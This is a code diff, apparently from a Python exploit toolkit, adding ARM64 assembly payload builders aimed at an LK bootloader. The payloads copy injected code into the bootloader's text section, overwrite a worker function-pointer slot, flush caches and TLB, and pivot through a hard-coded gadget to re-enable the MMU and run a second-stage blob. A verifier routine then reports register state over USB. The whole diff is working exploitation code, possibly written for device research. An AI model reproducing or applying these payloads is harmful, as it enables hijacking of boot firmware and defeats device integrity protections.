@@ -1100,6 +1100,143 @@ cmp_loop:
     """)
 
 
+SMP_TEXT_DEST = TEXT_STAGE2_ADDR          # 0xf493c980
+SMP_TEXT_VERIFY_ADDR = SMP_TEXT_DEST + 0x80  # 0xf493ca00
+SMP_GETTER_SLOT = 0xF4F00690              # v3 SMP worker job getter
+
+
+def smp_text_wrapper_code(marker_addr=0xF4F00400, value=0x1337C0DE):
+    """BTI + PAC/BTI-compatible SMP getter wrapper for LK text."""
+    return BTI_JC + smp_marker_wrapper_code(marker_addr, value)
+
+
+def smp_text_verify_stage2(wrapper_addr=SMP_TEXT_DEST,
+                           marker_addr=0xF4F00400,
+                           slot=SMP_GETTER_SLOT,
+                           tx_fn=0xF480FE9C, job=0xE0000400):
+    """MMU-on verifier: call the text wrapper with the worker ABI, stream frames.
+
+    Sets up a dummy job object at `job` with [job+0x28] = 0x1234, calls the
+    text wrapper via `blr x9` (x0 = job, w1 = 0), then streams 7 x 8-byte
+    frames through LK USB TX: "SMPTXT!", marker, SCTLR_EL1, DAIF, CurrentEL,
+    w0 result (expect 0x1234), and [slot] (expect wrapper_addr).  Spins.
+    """
+    return BTI_JC + asm(f"""
+    movz x9, #0xfe00
+    movk x9, #0xe00f, lsl #16
+    mov sp, x9
+    {_imm64('x19', job)}
+    movz w20, #0x1234
+    str w20, [x19, #0x28]
+    mov x0, x19
+    mov w1, #0
+    {_imm64('x9', wrapper_addr)}
+    blr x9
+    mov w20, w0
+    {_imm64('x19', marker_addr)}
+    add x22, sp, #0x00
+    mov w23, #7
+    {_imm64('x21', 0x2154584554504d53)}   // "SMPTEXT!"
+    str x21, [sp, #0x00]
+    ldr x21, [x19]
+    str x21, [sp, #0x08]
+    ldr x21, [x19, #8]
+    str x21, [sp, #0x10]
+    ldr x21, [x19, #0x10]
+    str x21, [sp, #0x18]
+    ldr x21, [x19, #0x18]
+    str x21, [sp, #0x20]
+    mov x21, x20
+    str x21, [sp, #0x28]
+    {_imm64('x21', slot)}
+    ldr x21, [x21]
+    str x21, [sp, #0x30]
+    mov x20, sp
+    add x21, sp, #0x40
+    dc civac, x20
+    add x20, sp, #0x40
+    dc civac, x20
+    dsb sy
+    bl send_frames
+spin:
+    b spin
+send_frames:
+    stp x29, x30, [sp, #-0x10]!
+    mov x29, sp
+sf_loop:
+    mov x0, x22
+    mov w1, #8
+    {_imm64('x9', tx_fn)}
+    blr x9
+    add x22, x22, #8
+    subs w23, w23, #1
+    b.ne sf_loop
+    ldp x29, x30, [sp], #0x10
+    ret
+    """)
+
+
+def text_smp_install_payload(wrapper, stage2, dest=SMP_TEXT_DEST,
+                             stage2_addr=SMP_TEXT_VERIFY_ADDR,
+                             slot=SMP_GETTER_SLOT,
+                             payload_base=0xC5000000, blob_off=0x400):
+    """MMU-off reply payload: install wrapper + stage2 into LK text and patch slot.
+
+    Copies `wrapper` to `dest` and `stage2` to `stage2_addr`, writes `dest` to
+    `[slot]`, cleans cache lines (text and slot), flushes I-cache/TLB, then
+    re-enables the MMU via the 0xf481db4c gadget with x30 = `stage2_addr`.
+    Both blobs are embedded at `payload_base + blob_off`.
+    """
+    src_w = payload_base + blob_off
+    src_s = src_w + len(wrapper)
+    blobs = wrapper + stage2
+    code = asm(f"""
+    {_imm64('x19', src_w)}
+    {_imm64('x20', dest)}
+    mov w21, #{len(wrapper)}
+copy_w:
+    ldrb w22, [x19], #1
+    strb w22, [x20], #1
+    subs w21, w21, #1
+    b.ne copy_w
+    {_imm64('x19', src_s)}
+    {_imm64('x20', stage2_addr)}
+    mov w21, #{len(stage2)}
+copy_s:
+    ldrb w22, [x19], #1
+    strb w22, [x20], #1
+    subs w21, w21, #1
+    b.ne copy_s
+    {_imm64('x20', slot)}
+    {_imm64('x21', dest)}
+    str x21, [x20]
+    dc civac, x20
+    {_imm64('x20', dest)}
+    add x23, x20, #0x100
+clean:
+    dc civac, x20
+    add x20, x20, #0x40
+    cmp x20, x23
+    b.lo clean
+    dsb sy
+    ic ialluis
+    dsb ish
+    isb
+    tlbi vmalle1is
+    dsb ish
+    isb
+    {_imm64('x30', stage2_addr)}
+    movz x9, #0xdb4c
+    movk x9, #0xf481, lsl #16
+    br x9
+spin:
+    b spin
+    """)
+    if len(code) > blob_off:
+        raise ValueError("writer code overlaps the embedded blobs")
+    return code + bytes(blob_off - len(code)) + blobs
+
+
 def text_stage_payload(stage2, dest=TEXT_STAGE2_ADDR, payload_base=0xC5000000,
                        blob_off=0x400):
     """MMU-off reply payload: copy `stage2` into LK text, clean caches, enable
